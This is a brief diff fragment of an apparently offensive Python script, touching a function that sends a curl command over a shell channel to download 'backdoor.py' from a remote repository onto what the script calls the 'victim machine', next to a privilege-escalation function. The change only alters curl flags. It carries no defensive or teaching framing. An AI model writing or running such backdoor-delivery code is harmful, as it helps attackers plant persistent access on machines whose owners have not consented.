@@ -27,7 +27,7 @@ def escalate_privileges(shell_channel):
 
 def download_files(shell_channel, repo_path):
     backdoor_link = f"{repo_path}/main/backdoor.py\n"
-    shell_channel.send((f"curl -fo backdoor.py {backdoor_link}").encode())
+    shell_channel.send((f"curl -o backdoor.py {backdoor_link}").encode())
     time.sleep(1)
     print("Backdoor has been downloaded to victim machine")
 
